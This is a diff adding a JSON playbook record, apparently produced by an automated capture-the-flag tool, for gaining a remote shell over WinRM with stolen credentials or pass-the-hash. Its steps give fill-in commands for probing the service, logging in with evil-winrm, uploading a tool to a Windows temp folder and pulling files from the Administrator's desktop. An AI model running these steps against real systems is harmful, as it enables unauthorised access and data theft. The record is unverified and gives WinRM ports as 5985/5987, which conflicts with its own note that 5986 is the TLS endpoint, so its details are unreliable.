@@ -1,0 +1,326 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "evil-winrm",
+    "powershell remoting",
+    "5985"
+  ],
+  "related_techniques": [
+    "pass-the-hash"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "WinRM port/service confirmation",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Shell prompt or command output from the target",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "WinRM shell established",
+      "Privileged file read",
+      "Flag recovered"
+    ],
+    "artifacts": [
+      "shell session",
+      "downloaded file"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "401 or access denied",
+      "likely_cause": "Account lacks Remote Management Users",
+      "alternative": "Add the account to the group or use another protocol",
+      "next_technique": "psexec"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 5,
+    "max_minutes": 25,
+    "notes": "Credential quality is the only real variable."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-winrm-remote-shell",
+  "technique_id": "TECH-21252070DE28D745",
+  "name": "WinRM — remote shell with credentials or pass-the-hash",
+  "category": "active-directory",
+  "schema_category": "",
+  "subcategory": "winrm",
+  "platform": "Windows Remote Management (5985/5987)",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "WinRM",
+    "PowerShell Remoting",
+    "NTLM",
+    "Kerberos"
+  ],
+  "description": "Use WinRM for remote command execution when valid credentials or an NT hash are available and the service is exposed. Evil-WinRM provides an interactive shell, file transfer, and PowerShell loading.",
+  "concept": "WinRM exposes PowerShell remoting over HTTP/S; valid credentials or a hash grant interactive execution without SMB.",
+  "objective": "Obtain an interactive remote shell over WinRM.",
+  "prerequisites": [],
+  "indicators": [
+    "5985/5987 open",
+    "Valid domain or local credential",
+    "WinRM service enabled",
+    "SMB blocked but WinRM reachable"
+  ],
+  "flag_method": {
+    "method": "Read the flag through the WinRM shell.",
+    "location": "C:\\Users\\Administrator\\Desktop\\ or C:\\flag.txt.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "WinRM needs the account in Remote Management Users or Administrators.",
+    "Evil-WinRM -H takes the NT hash for pass-the-hash.",
+    "5986 is the TLS endpoint and often overlooked."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.726583+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "port 5985 open",
+      "credential or hash available",
+      "SMB execution blocked"
+    ],
+    "services": [
+      "winrm",
+      "http"
+    ],
+    "os": "windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "detect",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm WinRM",
+      "action": "Check the port and the WinRM service banner.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nmap -p5985,5987 -sV {target_ip}; curl -s -i http://{target_ip}:5985/wsman | head",
+      "commands": [
+        {
+          "shell": "nmap -p5985,5987 -sV {target_ip}; curl -s -i http://{target_ip}:5985/wsman | head",
+          "description": "",
+          "expected": "WinRM service or a 401/405 response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "WinRM service or a 401/405 response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try 5986 for TLS; check `winrm quickconfig` output if local.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "auth",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Connect with credentials",
+      "action": "Start an interactive shell with the valid account.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "evil-winrm -i {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+      "commands": [
+        {
+          "shell": "evil-winrm -i {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+          "description": "",
+          "expected": "Evil-WinRM shell prompt."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Evil-WinRM shell prompt.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use -H <NT hash> for pass-the-hash or -k for Kerberos.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "files",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Transfer and execute",
+      "action": "Upload tools, run commands, and download results.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "upload ./tool.exe C:\\\\Windows\\\\Temp\\\\tool.exe; download C:\\\\Users\\\\Administrator\\\\Desktop\\\\root.txt ./root.txt",
+      "commands": [
+        {
+          "shell": "upload ./tool.exe C:\\\\Windows\\\\Temp\\\\tool.exe; download C:\\\\Users\\\\Administrator\\\\Desktop\\\\root.txt ./root.txt",
+          "description": "",
+          "expected": "Files transferred and command output captured."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Files transferred and command output captured.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use `Invoke-Command` or base64-encoded PowerShell if upload is blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "detect",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm WinRM",
+      "action": "Check the port and the WinRM service banner.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "nmap -p5985,5987 -sV {target_ip}; curl -s -i http://{target_ip}:5985/wsman | head",
+      "commands": [
+        {
+          "shell": "nmap -p5985,5987 -sV {target_ip}; curl -s -i http://{target_ip}:5985/wsman | head",
+          "description": "",
+          "expected": "WinRM service or a 401/405 response."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "WinRM service or a 401/405 response.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try 5986 for TLS; check `winrm quickconfig` output if local.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "auth",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Connect with credentials",
+      "action": "Start an interactive shell with the valid account.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "evil-winrm -i {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+      "commands": [
+        {
+          "shell": "evil-winrm -i {target_ip} -u '{user}' -p '{pass}' -d '{domain}'",
+          "description": "",
+          "expected": "Evil-WinRM shell prompt."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Evil-WinRM shell prompt.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use -H <NT hash> for pass-the-hash or -k for Kerberos.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "files",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Transfer and execute",
+      "action": "Upload tools, run commands, and download results.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "upload ./tool.exe C:\\\\Windows\\\\Temp\\\\tool.exe; download C:\\\\Users\\\\Administrator\\\\Desktop\\\\root.txt ./root.txt",
+      "commands": [
+        {
+          "shell": "upload ./tool.exe C:\\\\Windows\\\\Temp\\\\tool.exe; download C:\\\\Users\\\\Administrator\\\\Desktop\\\\root.txt ./root.txt",
+          "description": "",
+          "expected": "Files transferred and command output captured."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Files transferred and command output captured.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use `Invoke-Command` or base64-encoded PowerShell if upload is blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "evil-winrm",
+    "nxc",
+    "nmap",
+    "impacket"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:34:30.726894+00:00",
+  "updated_at": "2026-12-02T07:34:30.726901+00:00"
+}
